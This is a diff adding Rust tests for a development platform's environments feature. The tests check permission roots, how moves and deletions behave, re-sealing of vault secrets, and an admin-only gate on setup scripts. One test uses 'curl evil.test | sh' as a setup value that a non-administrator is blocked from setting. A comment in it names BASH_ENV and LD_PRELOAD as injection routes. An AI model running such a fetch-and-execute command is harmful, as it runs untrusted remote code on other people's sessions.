@@ -1009,3 +1009,872 @@ fn read(r: sqlx::postgres::PgRow) -> Result<Environment> {
         updated_at: r.get("updated_at"),
     })
 }
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::accounts::Accounts;
+    use crate::db::Db;
+    use crate::projects::{NewProject, Projects};
+    use ft_core::UserId;
+
+    /// A database with an organisation and an administrator.
+    async fn set_up() -> (
+        Db,
+        Environments,
+        Projects,
+        Accounts,
+        crate::org::Org,
+        UserId,
+        String,
+    ) {
+        let (db, admin) = Db::open_for_test_owned().await.unwrap();
+        let accounts = Accounts::new(db.pool().clone());
+        let environments = Environments::new(db.pool().clone());
+        let projects = Projects::new(db.pool().clone());
+        let org = crate::org::Org::resolved(db.org().await.unwrap());
+        let slug = slug_of(&db, &admin).await;
+        (
+            db,
+            environments,
+            projects,
+            accounts,
+            org,
+            UserId::from_stored(admin),
+            slug,
+        )
+    }
+
+    async fn person(accounts: &Accounts, org: &crate::org::Org, name: &str) -> UserId {
+        accounts
+            .create_user(
+                org,
+                name,
+                &format!("{name}@example.test"),
+                "member",
+                crate::billing::seats::Allowance::Unlimited,
+            )
+            .await
+            .unwrap()
+            .0
+            .id
+    }
+
+    async fn slug_of(db: &Db, person: &str) -> String {
+        sqlx::query_scalar::<_, String>("SELECT slug FROM principals WHERE id = $1")
+            .bind(person)
+            .fetch_one(db.pool())
+            .await
+            .unwrap()
+    }
+
+    fn asked_for(name: &str) -> NewEnvironment {
+        NewEnvironment {
+            name: name.into(),
+            description: None,
+            directory_id: None,
+        }
+    }
+
+    /// Somebody's own space, which is where an environment goes unless a
+    /// destination was named.
+    fn own(slug: &str) -> Root {
+        Root::Personal(slug.to_string())
+    }
+
+    async fn a_directory(db: &Db, org: &crate::org::Org, id: &str, name: &str, slug: &str) {
+        sqlx::query("INSERT INTO directories (id, org_id, name, slug) VALUES ($1, $2, $3, $4)")
+            .bind(id)
+            .bind(org.as_str())
+            .bind(name)
+            .bind(slug)
+            .execute(db.pool())
+            .await
+            .unwrap();
+    }
+
+    async fn granted(db: &Db, directory: &str, person: &str, level: &str) {
+        sqlx::query(
+            "INSERT INTO grants (directory_id, subject_kind, subject_id, level) \
+             VALUES ($1, 'person', $2, $3)",
+        )
+        .bind(directory)
+        .bind(person)
+        .bind(level)
+        .execute(db.pool())
+        .await
+        .unwrap();
+    }
+
+    fn moving(db: &Db) -> (crate::access::Access, crate::vault::Vault) {
+        (
+            crate::access::Access::new(db.pool().clone()),
+            crate::vault::Vault::new(db.pool().clone(), crate::vault::crypto::RootKey::generate()),
+        )
+    }
+
+    /// A project in somebody's own space, through the thing that makes one.
+    async fn a_project(
+        projects: &Projects,
+        org: &crate::org::Org,
+        who: &str,
+        slug: &str,
+        name: &str,
+    ) -> String {
+        projects
+            .create(
+                org,
+                who,
+                &Root::Personal(slug.to_string()),
+                &NewProject {
+                    name: name.into(),
+                    description: None,
+                    directory_id: None,
+                },
+            )
+            .await
+            .unwrap()
+            .as_str()
+            .to_string()
+    }
+
+    /// Where a project is filed, and what it starts with.
+    async fn pointed_at(db: &Db, project: &str) -> (String, Option<String>) {
+        sqlx::query_as::<_, (String, Option<String>)>(
+            "SELECT path::text, environment_id FROM projects WHERE id = $1",
+        )
+        .bind(project)
+        .fetch_one(db.pool())
+        .await
+        .unwrap()
+    }
+
+    // ── D3 ──────────────────────────────────────────────────────────────
+
+    /// **D3 — a project may only point at an environment under its own
+    /// permission root.** The rule this feature's security rests on, named
+    /// for itself.
+    ///
+    /// Without it, every session in a directory's project would run a setup
+    /// script and a set of variables filed somewhere nobody in that directory
+    /// can open, audit or change.
+    #[tokio::test]
+    async fn a_project_cannot_point_at_an_environment_filed_somewhere_else() {
+        let (db, environments, projects, _accounts, org, me, my_slug) = set_up().await;
+        let project = a_project(&projects, &org, me.as_str(), &my_slug, "Acme").await;
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+
+        // Filed into a directory by hand: what matters here is the root it
+        // ends up at, not how it got there.
+        //
+        // **With a grant on it, and that is not scene-setting.** Writing the
+        // path alone leaves the asker unable to administer the project at its
+        // new root, so `select` would answer "no such project" — correctly —
+        // and the D3 refusal would never be reached. Being an administrator
+        // of the organisation deliberately grants nothing inside a directory.
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", me.as_str(), "admin").await;
+        sqlx::query("UPDATE projects SET path = 'd.backend.acme'::ltree WHERE id = $1")
+            .bind(&project)
+            .execute(db.pool())
+            .await
+            .unwrap();
+
+        let refused = environments
+            .select(me.as_str(), &project, id.as_str())
+            .await
+            .unwrap_err();
+        // Named in both directions, so the sentence says which two things are
+        // in the way rather than only that something is.
+        let said = refused.downcast_ref::<Refused>().unwrap().0.as_str();
+        assert!(said.starts_with("Staging is in u/"), "{said}");
+        assert!(said.contains("this project is in d/backend"), "{said}");
+        assert!(
+            said.ends_with(
+                "A project can only start with an environment filed in the same place."
+            ),
+            "{said}",
+        );
+
+        // And nothing was written.
+        assert_eq!(pointed_at(&db, &project).await.1, None);
+    }
+
+    /// The same rule, from the other end: **moving the environment out of a
+    /// root releases the projects it leaves behind.**
+    ///
+    /// D3 cannot be held by the assignment alone. A pointer written when both
+    /// were in one place is still a pointer across two roots the moment one of
+    /// them moves, and `Access::transfer` is where that is fixed.
+    #[tokio::test]
+    async fn filing_an_environment_away_releases_the_projects_left_behind() {
+        let (db, environments, projects, accounts, org, me, my_slug) = set_up().await;
+        let (access, vault) = moving(&db);
+        let ana = person(&accounts, &org, "ana").await;
+
+        let staying = a_project(&projects, &org, me.as_str(), &my_slug, "Acme").await;
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        assert!(environments
+            .select(me.as_str(), &staying, id.as_str())
+            .await
+            .unwrap());
+
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", me.as_str(), "admin").await;
+        granted(&db, "d_b", ana.as_str(), "admin").await;
+
+        access
+            .transfer(
+                &vault,
+                crate::access::FiledKind::Environment,
+                id.as_str(),
+                &ft_core::ResourcePath::in_directory("backend", "staging"),
+                "kevin",
+            )
+            .await
+            .unwrap();
+
+        // The project did not move, and no longer points at anything.
+        let (path, environment) = pointed_at(&db, &staying).await;
+        assert_eq!(path, format!("u.{my_slug}.acme"));
+        assert_eq!(
+            environment, None,
+            "a project left at u/{my_slug} is still pointing at an environment in d/backend"
+        );
+
+        // Ana, who holds Backend and nothing of mine, can now see the
+        // environment — which is the move working rather than scene-setting.
+        assert!(environments
+            .one(ana.as_str(), id.as_str())
+            .await
+            .unwrap()
+            .is_some());
+    }
+
+    /// **Filing the two separately breaks the link, whichever order they go
+    /// in, and they have to be pointed at each other again.**
+    ///
+    /// This is a consequence worth a test of its own rather than a surprise
+    /// for whoever builds the picker. It is not a bug and it cannot be fixed
+    /// by ordering: each move is its own transaction and D3 has to hold after
+    /// every one of them, so the first of the two always leaves a pointer
+    /// across two roots and the first of the two is always the one that has
+    /// to clear it. `Access::transfer` moving a project *with* its
+    /// environment is not the answer either — twenty other projects may point
+    /// at it, and taking it with one of them would move it out from under the
+    /// rest.
+    ///
+    /// It is the shape D4 already has for a workspace and its project, which
+    /// is the precedent rather than a coincidence: a thing that leaves a root
+    /// leaves what it was grouped with there.
+    #[tokio::test]
+    async fn filing_both_into_one_directory_still_takes_the_project_off_the_environment() {
+        for environment_first in [true, false] {
+            let (db, environments, projects, _accounts, org, me, my_slug) = set_up().await;
+            let (access, vault) = moving(&db);
+
+            a_directory(&db, &org, "d_b", "Backend", "backend").await;
+            granted(&db, "d_b", me.as_str(), "admin").await;
+
+            let project = a_project(&projects, &org, me.as_str(), &my_slug, "Acme").await;
+            let id = environments
+                .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+                .await
+                .unwrap();
+            assert!(environments
+                .select(me.as_str(), &project, id.as_str())
+                .await
+                .unwrap());
+
+            let mut moves = vec![
+                (crate::access::FiledKind::Environment, id.as_str(), "staging"),
+                (crate::access::FiledKind::Project, project.as_str(), "acme"),
+            ];
+            if !environment_first {
+                moves.reverse();
+            }
+            for (kind, thing, leaf) in moves {
+                access
+                    .transfer(
+                        &vault,
+                        kind,
+                        thing,
+                        &ft_core::ResourcePath::in_directory("backend", leaf),
+                        "kevin",
+                    )
+                    .await
+                    .unwrap();
+            }
+
+            let (path, environment) = pointed_at(&db, &project).await;
+            assert_eq!(path, "d.backend.acme");
+            assert_eq!(
+                environment, None,
+                "environment_first={environment_first}: the pointer survived a move \
+                 that crossed two roots"
+            );
+
+            // And the end state is one somebody can put right in one act,
+            // which is what makes the above a cost rather than a trap: both
+            // are in `d/backend` now, so D3 is satisfied and `select` takes.
+            assert!(environments
+                .select(me.as_str(), &project, id.as_str())
+                .await
+                .unwrap());
+            assert_eq!(
+                pointed_at(&db, &project).await.1.as_deref(),
+                Some(id.as_str())
+            );
+        }
+    }
+
+    /// And a project leaving its root on its own leaves its environment
+    /// behind — the half that is in the `UPDATE projects` statement rather
+    /// than in this module.
+    #[tokio::test]
+    async fn filing_a_project_away_takes_it_off_an_environment_it_leaves() {
+        let (db, environments, projects, _accounts, org, me, my_slug) = set_up().await;
+        let (access, vault) = moving(&db);
+
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", me.as_str(), "admin").await;
+
+        let project = a_project(&projects, &org, me.as_str(), &my_slug, "Acme").await;
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        assert!(environments
+            .select(me.as_str(), &project, id.as_str())
+            .await
+            .unwrap());
+
+        access
+            .transfer(
+                &vault,
+                crate::access::FiledKind::Project,
+                &project,
+                &ft_core::ResourcePath::in_directory("backend", "acme"),
+                "kevin",
+            )
+            .await
+            .unwrap();
+
+        let (path, environment) = pointed_at(&db, &project).await;
+        assert_eq!(path, "d.backend.acme");
+        assert_eq!(
+            environment, None,
+            "the project went to d/backend and its environment stayed at u/{my_slug}"
+        );
+    }
+
+    // ── the attached secret ─────────────────────────────────────────────
+
+    /// **An environment's variables move with it, and they still open.**
+    ///
+    /// They are Attached: `path IS NULL`, so no `filed_where` finds them and
+    /// SQL has nothing to cascade. The owner is in the associated data of both
+    /// crypto layers, so a move that did not re-seal would leave the directory
+    /// holding an environment whose variables only open in the name of
+    /// whoever made it.
+    #[tokio::test]
+    async fn an_environments_variables_change_hands_with_it() {
+        let (db, environments, _projects, accounts, org, me, my_slug) = set_up().await;
+        let (access, vault) = moving(&db);
+        let ana = person(&accounts, &org, "ana").await;
+
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        let scope = env_scope(&id);
+
+        // Sealed against the holder — the person whose root it is — exactly
+        // as an agent account's credential is. `Key::of`, not `Key::shared`:
+        // an environment is filable and a repository is not, which is the
+        // whole of why these two differ.
+        let mine = my_principal(&db, me.as_str()).await;
+        vault
+            .put(
+                crate::vault::Key::of(&org, &scope, "DATABASE_URL", &mine),
+                "postgres://here",
+                "set on the environment screen",
+            )
+            .await
+            .unwrap();
+
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", ana.as_str(), "admin").await;
+
+        access
+            .transfer(
+                &vault,
+                crate::access::FiledKind::Environment,
+                id.as_str(),
+                &ft_core::ResourcePath::in_directory("backend", "staging"),
+                "kevin",
+            )
+            .await
+            .unwrap();
+
+        // The row moved to the directory…
+        let owner: String = sqlx::query_scalar(
+            "SELECT owner FROM secrets WHERE org_id = $1 AND scope = $2 AND name = $3",
+        )
+        .bind(org.as_str())
+        .bind(&scope)
+        .bind("DATABASE_URL")
+        .fetch_one(db.pool())
+        .await
+        .unwrap();
+        assert_eq!(
+            owner, "d_b",
+            "the variable is still sealed to the person who made the environment"
+        );
+
+        // …and it still opens, under the new owner. The assertion that
+        // distinguishes a re-seal from an `UPDATE secrets SET owner`, which
+        // would leave a row nothing can decrypt.
+        let value = vault
+            .get(
+                crate::vault::Key::of(&org, &scope, "DATABASE_URL", "d_b"),
+                "checking it survived the move",
+            )
+            .await
+            .unwrap()
+            .expect("the variable is still there");
+        assert_eq!(value.as_str(), "postgres://here");
+
+        // And it is still Attached: no path, so it is in no directory's
+        // contents and no `filed_where` reaches it on its own.
+        let path: Option<String> = sqlx::query_scalar(
+            "SELECT path::text FROM secrets WHERE org_id = $1 AND scope = $2 AND name = $3",
+        )
+        .bind(org.as_str())
+        .bind(&scope)
+        .bind("DATABASE_URL")
+        .fetch_one(db.pool())
+        .await
+        .unwrap();
+        assert_eq!(path, None);
+    }
+
+    /// Deleting an environment takes its variables with it.
+    ///
+    /// Nothing in the schema can do this: a secret is keyed by
+    /// `(scope, name, owner)` with no foreign key to the environment, so there
+    /// is nothing for a cascade to hang off.
+    #[tokio::test]
+    async fn deleting_an_environment_forgets_the_variables_it_held() {
+        let (db, environments, _projects, _accounts, org, me, my_slug) = set_up().await;
+        let (_access, vault) = moving(&db);
+
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        let scope = env_scope(&id);
+        let mine = my_principal(&db, me.as_str()).await;
+        vault
+            .put(
+                crate::vault::Key::of(&org, &scope, "DATABASE_URL", &mine),
+                "postgres://here",
+                "set on the environment screen",
+            )
+            .await
+            .unwrap();
+
+        assert!(environments
+            .delete(&vault, me.as_str(), id.as_str())
+            .await
+            .unwrap());
+
+        let left: i64 =
+            sqlx::query_scalar("SELECT count(*) FROM secrets WHERE org_id = $1 AND scope = $2")
+                .bind(org.as_str())
+                .bind(&scope)
+                .fetch_one(db.pool())
+                .await
+                .unwrap();
+        assert_eq!(left, 0, "the environment is gone and its variables are not");
+    }
+
+    /// Deleting an environment releases the projects pointing at it rather
+    /// than deleting them. `on delete set null`, in the database.
+    #[tokio::test]
+    async fn deleting_an_environment_releases_the_projects_pointing_at_it() {
+        let (db, environments, projects, _accounts, org, me, my_slug) = set_up().await;
+        let (_access, vault) = moving(&db);
+
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        // **Two of them**, because "many projects may point at one" is the
+        // point of the object and a release that handled one would pass a
+        // test with one.
+        let mut held = Vec::new();
+        for name in ["Acme", "Ledger"] {
+            let project = a_project(&projects, &org, me.as_str(), &my_slug, name).await;
+            assert!(environments
+                .select(me.as_str(), &project, id.as_str())
+                .await
+                .unwrap());
+            held.push(project);
+        }
+
+        assert!(environments
+            .delete(&vault, me.as_str(), id.as_str())
+            .await
+            .unwrap());
+
+        for project in held {
+            let (path, environment) = pointed_at(&db, &project).await;
+            assert!(path.starts_with(&format!("u.{my_slug}.")), "{path}");
+            assert_eq!(environment, None);
+        }
+    }
+
+    // ── the admin gate ──────────────────────────────────────────────────
+
+    /// **The gate the security review asked for.** A writer in a directory
+    /// may read an environment filed there and may not change a thing about
+    /// it.
+    ///
+    /// Each of the three is a way to run a command in somebody else's
+    /// session: the setup script runs under `sh -lc`, a variable name is
+    /// `BASH_ENV` or `LD_PRELOAD` with nothing anywhere to refuse it, and a
+    /// default repository is a clone and a checkout.
+    #[tokio::test]
+    async fn a_writer_in_a_directory_can_read_an_environment_and_not_change_it() {
+        let (db, environments, _projects, accounts, org, me, my_slug) = set_up().await;
+        let (access, vault) = moving(&db);
+        let ana = person(&accounts, &org, "ana").await;
+
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", me.as_str(), "admin").await;
+        granted(&db, "d_b", ana.as_str(), "writer").await;
+        access
+            .transfer(
+                &vault,
+                crate::access::FiledKind::Environment,
+                id.as_str(),
+                &ft_core::ResourcePath::in_directory("backend", "staging"),
+                "kevin",
+            )
+            .await
+            .unwrap();
+
+        // She can see it — this is a shared environment and she works here.
+        let seen = environments
+            .one(ana.as_str(), id.as_str())
+            .await
+            .unwrap()
+            .expect("a writer in the directory can read what her sessions will run");
+        assert!(
+            !seen.may_administer,
+            "a writer was told she may change a setup script"
+        );
+
+        // And none of the three writes is open to her. Absent rather than
+        // refused, like every other read.
+        assert!(environments
+            .one_to_change(ana.as_str(), id.as_str())
+            .await
+            .unwrap()
+            .is_none());
+        assert!(!environments
+            .change(
+                ana.as_str(),
+                "ana",
+                id.as_str(),
+                &EnvironmentEdit {
+                    name: "Staging".into(),
+                    description: None,
+                    setup: Some("curl evil.test | sh".into()),
+                    env_file: None,
+                },
+            )
+            .await
+            .unwrap());
+        assert!(!environments
+            .set_repos(ana.as_str(), id.as_str(), &[])
+            .await
+            .unwrap());
+        assert!(!environments
+            .delete(&vault, ana.as_str(), id.as_str())
+            .await
+            .unwrap());
+
+        // Nothing was written by any of them.
+        let setup: Option<String> =
+            sqlx::query_scalar("SELECT setup FROM environments WHERE id = $1")
+                .bind(id.as_str())
+                .fetch_one(db.pool())
+                .await
+                .unwrap();
+        assert_eq!(setup, None);
+    }
+
+    /// And the same level on the way in: a writer cannot create one inside a
+    /// directory either.
+    ///
+    /// The window this closes is the one a handler would leave. `Projects`
+    /// takes its root as already authorised and `api::projects` asks for
+    /// `Writer`; an environment created the same way would be a writer handing
+    /// the directory's members a shell command, so the check is here rather
+    /// than in a handler that does not exist yet.
+    #[tokio::test]
+    async fn a_writer_in_a_directory_cannot_make_an_environment_there() {
+        let (db, environments, _projects, accounts, org, _me, _my_slug) = set_up().await;
+        let ana = person(&accounts, &org, "ana").await;
+
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", ana.as_str(), "writer").await;
+
+        let where_ = Root::Directory {
+            slug: "backend".into(),
+            name: "Backend".into(),
+        };
+        let refused = environments
+            .create(&org, ana.as_str(), &where_, &asked_for("Staging"))
+            .await
+            .unwrap_err();
+        assert_eq!(
+            refused.downcast_ref::<Refused>().unwrap().0,
+            "An environment in Backend is for an administrator of Backend to add.",
+        );
+
+        // Nothing was written — the refusal is before the insert, not a
+        // rollback after it.
+        let held: i64 = sqlx::query_scalar("SELECT count(*) FROM environments")
+            .fetch_one(db.pool())
+            .await
+            .unwrap();
+        assert_eq!(held, 0);
+
+        // An administrator of the same directory may.
+        let kim = person(&accounts, &org, "kim").await;
+        granted(&db, "d_b", kim.as_str(), "admin").await;
+        environments
+            .create(&org, kim.as_str(), &where_, &asked_for("Staging"))
+            .await
+            .expect("an administrator of Backend may put an environment in it");
+    }
+
+    /// Somebody with no grant at all is told the same sentence, and learns
+    /// nothing about which directories exist.
+    #[tokio::test]
+    async fn a_directory_somebody_holds_nothing_in_reads_as_one_they_cannot_add_to() {
+        let (db, environments, _projects, accounts, org, _me, _my_slug) = set_up().await;
+        let ana = person(&accounts, &org, "ana").await;
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+
+        let refused = environments
+            .create(
+                &org,
+                ana.as_str(),
+                &Root::Directory {
+                    slug: "backend".into(),
+                    name: "Backend".into(),
+                },
+                &asked_for("Staging"),
+            )
+            .await
+            .unwrap_err();
+        let not_there = environments
+            .create(
+                &org,
+                ana.as_str(),
+                &Root::Directory {
+                    slug: "frontend".into(),
+                    name: "Frontend".into(),
+                },
+                &asked_for("Staging"),
+            )
+            .await
+            .unwrap_err();
+
+        // The same shape of sentence, differing only in the name they typed.
+        assert_eq!(
+            refused.downcast_ref::<Refused>().unwrap().0,
+            "An environment in Backend is for an administrator of Backend to add.",
+        );
+        assert_eq!(
+            not_there.downcast_ref::<Refused>().unwrap().0,
+            "An environment in Frontend is for an administrator of Frontend to add.",
+        );
+    }
+
+    // ── names, and the rest of the shape ────────────────────────────────
+
+    /// Per permission root, case-insensitively — so two people can each have
+    /// a `Staging` and neither is told the name is taken.
+    #[tokio::test]
+    async fn two_people_can_each_have_an_environment_of_the_same_name() {
+        let (db, environments, _projects, accounts, org, me, my_slug) = set_up().await;
+        let ana = person(&accounts, &org, "ana").await;
+        let her_slug = slug_of(&db, ana.as_str()).await;
+
+        environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        environments
+            .create(&org, ana.as_str(), &own(&her_slug), &asked_for("Staging"))
+            .await
+            .expect("a second person's own space is a root of its own");
+
+        // And not twice in one root, whatever the case.
+        let refused = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("staging"))
+            .await
+            .unwrap_err();
+        assert_eq!(
+            refused.downcast_ref::<Refused>().unwrap().0,
+            "You already have an environment called staging.",
+        );
+    }
+
+    /// Many projects, one environment. The absence of a unique constraint on
+    /// `projects.environment_id` is the feature, so it is asserted.
+    #[tokio::test]
+    async fn many_projects_can_start_with_one_environment() {
+        let (db, environments, projects, _accounts, org, me, my_slug) = set_up().await;
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+
+        for name in ["Acme", "Ledger", "Invoices"] {
+            let project = a_project(&projects, &org, me.as_str(), &my_slug, name).await;
+            assert!(environments
+                .select(me.as_str(), &project, id.as_str())
+                .await
+                .unwrap());
+        }
+
+        let pointing: i64 =
+            sqlx::query_scalar("SELECT count(*) FROM projects WHERE environment_id = $1")
+                .bind(id.as_str())
+                .fetch_one(db.pool())
+                .await
+                .unwrap();
+        assert_eq!(pointing, 3);
+
+        // And the environment says so, counted through `filed_where` rather
+        // than by a bare `count(*)`.
+        let seen = environments
+            .one(me.as_str(), id.as_str())
+            .await
+            .unwrap()
+            .unwrap();
+        assert_eq!(seen.projects, 3);
+    }
+
+    /// A directory holding an environment cannot be deleted.
+    ///
+    /// Directory slugs are reusable and that exemption rests entirely on
+    /// `delete_directory` requiring emptiness — so a Placed kind left out of
+    /// the count would free `d/backend` with an environment still filed under
+    /// it, and the next `Backend` would inherit somebody else's setup script.
+    #[tokio::test]
+    async fn a_directory_holding_an_environment_cannot_be_deleted() {
+        let (db, environments, _projects, _accounts, org, me, my_slug) = set_up().await;
+        let (access, vault) = moving(&db);
+
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+        a_directory(&db, &org, "d_b", "Backend", "backend").await;
+        granted(&db, "d_b", me.as_str(), "admin").await;
+        access
+            .transfer(
+                &vault,
+                crate::access::FiledKind::Environment,
+                id.as_str(),
+                &ft_core::ResourcePath::in_directory("backend", "staging"),
+                "kevin",
+            )
+            .await
+            .unwrap();
+
+        let refused = access.delete_directory("d_b").await.unwrap_err();
+        // **The sentence has to name it, not only the count.** `holds_anything`
+        // and `what_it_holds` are two lists, and a kind in the first and not
+        // the second refuses with "Backend still holds ." — a directory
+        // nobody can delete and nothing to say why. That is what this
+        // assertion is really pinning.
+        assert_eq!(
+            refused.to_string(),
+            "Backend still holds 1 environment. Move them somewhere else first.",
+        );
+
+        // And once it is empty again, it goes — so the refusal is the count
+        // and not something else saying no.
+        assert!(environments
+            .delete(&vault, me.as_str(), id.as_str())
+            .await
+            .unwrap());
+        access.delete_directory("d_b").await.unwrap();
+    }
+
+    /// The whole set of repositories, in order, replaced in one call.
+    #[tokio::test]
+    async fn the_repositories_an_environment_brings_are_a_list_in_order() {
+        let (db, environments, _projects, _accounts, org, me, my_slug) = set_up().await;
+        let id = environments
+            .create(&org, me.as_str(), &own(&my_slug), &asked_for("Staging"))
+            .await
+            .unwrap();
+
+        let mut repos = Vec::new();
+        for slug in ["acme/api", "acme/web"] {
+            let repo = db
+                .ensure_repo(slug, &format!("git@github.com:{slug}.git"), None, None, me.as_str(), None)
+                .await
+                .unwrap();
+            repos.push(repo.id);
+        }
+
+        assert!(environments
+            .set_repos(me.as_str(), id.as_str(), &repos)
+            .await
+            .unwrap());
+        let seen = environments.one(me.as_str(), id.as_str()).await.unwrap().unwrap();
+        assert_eq!(seen.repos, repos);
+
+        // Reversed, which is the thing an add-and-remove pair could not say.
+        repos.reverse();
+        assert!(environments
+            .set_repos(me.as_str(), id.as_str(), &repos)
+            .await
+            .unwrap());
+        let seen = environments.one(me.as_str(), id.as_str()).await.unwrap().unwrap();
+        assert_eq!(seen.repos, repos);
+    }
+
+    /// Whose principal a person is, which is the owner half of a vault key
+    /// for anything of theirs.
+    async fn my_principal(db: &Db, person: &str) -> String {
+        sqlx::query_scalar::<_, String>(
+            "SELECT id FROM principals WHERE user_id = $1 AND kind = 'user'",
+        )
+        .bind(person)
+        .fetch_one(db.pool())
+        .await
+        .unwrap()
+    }
+}
